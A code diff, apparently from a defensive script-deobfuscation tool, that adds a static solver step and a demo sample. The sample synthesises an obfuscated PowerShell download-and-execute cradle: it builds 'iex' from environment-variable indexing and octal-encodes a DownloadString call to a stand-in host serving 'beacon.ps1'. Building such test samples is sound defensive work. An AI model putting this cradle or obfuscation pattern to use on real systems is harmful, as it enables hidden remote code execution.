@@ -4,6 +4,7 @@
  */
 import { gunzipSync, inflateSync, unzlibSync } from 'fflate';
 import { extractIOCs, type ExtractedIOCs } from './irUtils';
+import { runStaticSolverStep } from './deobfSolver';
 import {
   bruteforceSingleByteXor,
   calcEntropy,
@@ -107,7 +108,7 @@ function runExtendedDeobfuscation(rawInput: string): {
   let current = rawInput.trim();
   if (!current) return { layers, finalText: '' };
 
-  for (let round = 0; round < 8; round++) {
+  for (let round = 0; round < 12; round++) {
     let changed = false;
 
     // A. Windows CMD Caret ^ obfuscation (e.g. p^o^w^e^r^s^h^e^l^l / c^m^d / h^t^t^p)
@@ -171,6 +172,20 @@ function runExtendedDeobfuscation(rawInput: string): {
         changed = true;
         continue;
       }
+    }
+
+    // C2. Static Expression Solver (Env-var indexing, .Replace chains, -split octal/hex/dec, arithmetic [char], XOR loops)
+    const solved = runStaticSolverStep(current);
+    if (solved && solved.output !== current) {
+      current = solved.output;
+      layers.push({
+        step: layers.length + 1,
+        technique: solved.technique,
+        description: solved.description,
+        output: current,
+      });
+      changed = true;
+      continue;
     }
 
     // D. Core pipeline (PS backtick, Bash ANSI-C/IFS, -f format, concat, fromCharCode, -enc, Base64+Gzip/Deflate/Zlib, URL, Unicode, Hex)
@@ -807,6 +822,18 @@ export const TEXT_DEMO_SAMPLES: Array<{ id: string; label: string; text: string 
         bin += String.fromCharCode(inner.charCodeAt(i) & 0xff, (inner.charCodeAt(i) >> 8) & 0xff);
       }
       return `p^o^w^e^r^s^h^e^l^l.exe -NoP -NonI -W Hidden -EncodedCommand ${btoa(bin)}`;
+    })(),
+  },
+  {
+    id: 'ps_solver',
+    label: 'Invoke-Obfuscation 静态求解',
+    text: (() => {
+      // Synthesize a realistic multi-stage Invoke-Obfuscation payload:
+      // 1) $env:ComSpec[4,15,25]-join'' -> 'iex'
+      // 2) Octal -split pipeline -> DownloadString('http://198.51.100.23:8080/beacon.ps1')
+      const cmd = `(New-Object Net.WebClient).DownloadString('http://198.51.100.23:8080/beacon.ps1')`;
+      const oct = Array.from(cmd, (c) => c.charCodeAt(0).toString(8)).join('z');
+      return `&($env:ComSpec[4,15,25]-join'') (("${oct}" -split 'z' | % { [char][convert]::ToInt16($_, 8) }) -join '')`;
     })(),
   },
   {
